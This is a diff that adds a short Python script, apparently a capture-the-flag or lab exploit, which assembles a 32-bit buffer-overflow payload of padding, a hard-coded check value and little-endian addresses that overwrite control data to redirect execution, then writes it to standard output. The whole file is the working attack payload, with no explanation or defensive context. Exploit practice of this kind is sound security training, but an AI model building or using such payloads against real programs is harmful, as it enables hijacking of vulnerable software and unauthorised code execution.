@@ -1,0 +1,14 @@
+#!/usr/bin/env python3
+import sys
+
+payload  = b"A"*8
+payload += (0xc54c3b6a).to_bytes(4,"little")
+payload += b"CCCC"
+payload += b"DDDD"
+payload += b"EEEE"
+payload += (0x08049196).to_bytes(4,"little")
+payload += (0x08049070).to_bytes(4,"little")
+payload += (0x41414141).to_bytes(4,"little")
+payload += (0x41414141).to_bytes(4,"little")
+
+sys.stdout.buffer.write(payload)
